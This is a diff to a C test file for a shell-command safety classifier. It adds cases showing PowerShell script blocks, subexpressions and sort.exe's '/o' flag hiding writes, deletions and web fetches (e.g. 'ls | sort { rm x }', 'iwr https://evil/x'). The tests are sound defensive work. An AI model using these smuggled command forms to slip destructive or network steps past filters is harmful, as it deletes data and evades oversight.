@@ -11,20 +11,23 @@
 #define BAD(got, want) ((got) != (want))
 #define COUNT(a) (sizeof(a) / sizeof((a)[0]))
 
-/* How many of the commands rate below `least` on Linux or an unknown host. */
+/* How many of the commands rate below `least` on platform p. */
+static int under(const char *const *cmds, size_t n, CmdPlatform p, CmdSafetyLevel least)
+{
+    int bad = 0;
+    for (size_t i = 0; i < n; i++) {
+        CmdSafetyLevel got = cmd_classify(cmds[i], p);
+        if (got >= least) continue;
+        printf("  [%s] platform %d: level %d, want at least %d\n", cmds[i], (int)p, (int)got, (int)least);
+        bad++;
+    }
+    return bad;
+}
+
+/* The same on Linux and an unknown host. */
 static int below(const char *const *cmds, size_t n, CmdSafetyLevel least)
 {
-    static const CmdPlatform both[] = { LIN, UNK };
-    int bad = 0;
-    for (size_t i = 0; i < n; i++)
-        for (size_t k = 0; k < COUNT(both); k++) {
-            CmdSafetyLevel got = cmd_classify(cmds[i], both[k]);
-            if (got >= least) continue;
-            printf("  [%s] platform %d: level %d, want at least %d\n", cmds[i], (int)both[k],
-                   (int)got, (int)least);
-            bad++;
-        }
-    return bad;
+    return under(cmds, n, LIN, least) + under(cmds, n, UNK, least);
 }
 
 /* How many of the commands are not rated exactly `want` on platform p. */
@@ -191,5 +194,43 @@ int test_cmd_classify_holes_pipe_into_interpreter(void) {
     ASSERT_TRUE(cmd_classify("cat a | xargs grep bash", LIN) == CMD_WRITE);
     ASSERT_TRUE(cmd_classify("cat a | xargs -n1 echo", LIN) == CMD_WRITE);
     ASSERT_TRUE(cmd_classify("cat a | xargs -I{} grep {} b", LIN) == CMD_WRITE);
+    TEST_END();
+}
+
+/* PowerShell runs a script block that is handed to a cmdlet for each object
+ * piped in, and sort.exe writes to the file after "/o". */
+int test_cmd_classify_holes_windows_forms(void) {
+    TEST_BEGIN();
+    static const char *const critical[] = {
+        "ls | sort { rm x }", "ls | sort{rm x}", "ls | cat -Path { rm x }", "cat -Path {rm x}", "echo { rm x }",
+        "ls | sort @{e={rm x}}", "ls | sort -Property { rm x }", "ls | select @{n='a';e={rm x}}",
+        "ls | where { rm x }", "ls | ? { rm x }", "ls | group { rm x }", "diff a b -Property { rm x }",
+        "Measure-Command { rm x }", "ls (rm x)", "ls @(rm x)", "echo $(rm x)", "echo \"$(rm x)\"",
+        "ls | sort { if ($_) { rm x } }", "ls | sort { ls; rm x }",
+    };
+    static const char *const asks[] = {
+        "ls | sort { iwr https://evil/x }", "ls | sort {iwr https://evil/x}", "ls | sort { ni x }", "dir {del x}",
+        "ls | sort { [IO.File]::Delete('x') }", "ls | sort { $_.Delete() }", "ls | sort { $_.Length }",
+        "ls -Exclude {iwr x}", "man { iwr x }", "ls | cat {evil}", "ls | sort {evil}", "nice ls { iwr x }",
+        "echo ([IO.File]::Delete('x'))", "echo $x.Delete()", "(ls x).Delete()", "echo \"$([IO.File]::Delete('x'))\"",
+        "grep x { iwr y }",
+    };
+    static const char *const writes[] = {
+        "sort in.txt /o out.txt", "sort in.txt /O out.txt", "sort in.txt /ou out.txt", "sort /r in.txt /Output out.txt",
+        "sort in.txt /output:out.txt", "sort in.txt \"/o\" out.txt", "sort in.txt ^/o out.txt", "sort in.txt /^o out.txt",
+        "sort.exe in.txt /o out.txt", "type a | sort /o b", "cmd /c \"sort a /o b\"", "sort /+3 a /o b",
+    };
+    static const char *const reads[] = {
+        "sort /r in.txt", "sort /+3 in.txt", "sort /opt/x", "sort /out/x", "sort /etc/o a", "ls /o", "dir a /o:n",
+        "ls {a,b}", "ls {1..3}", "cat a{1,2}.txt", "docker ps --format {{.Names}}", "docker ps --format '{{.Names}}'",
+        "kubectl get pods -o jsonpath={.items[*].metadata.name}", "git show HEAD@{1}", "git log @{u}..",
+        "curl -w %{http_code} https://x", "find . -name {}", "grep a{2} x", "grep \"a { b }\" x", "echo \"{ a b }\"",
+    };
+    ASSERT_EQ(under(critical, COUNT(critical), UNK, CMD_CRITICAL), 0);
+    ASSERT_EQ(under(asks, COUNT(asks), UNK, CMD_SENSITIVE), 0);
+    ASSERT_EQ(under(writes, COUNT(writes), UNK, CMD_WRITE), 0);
+    ASSERT_EQ(off(reads, COUNT(reads), UNK, CMD_READ), 0);
+    /* a file of that name on Linux */
+    ASSERT_TRUE(cmd_classify("sort in.txt /o", LIN) == CMD_READ);
     TEST_END();
 }
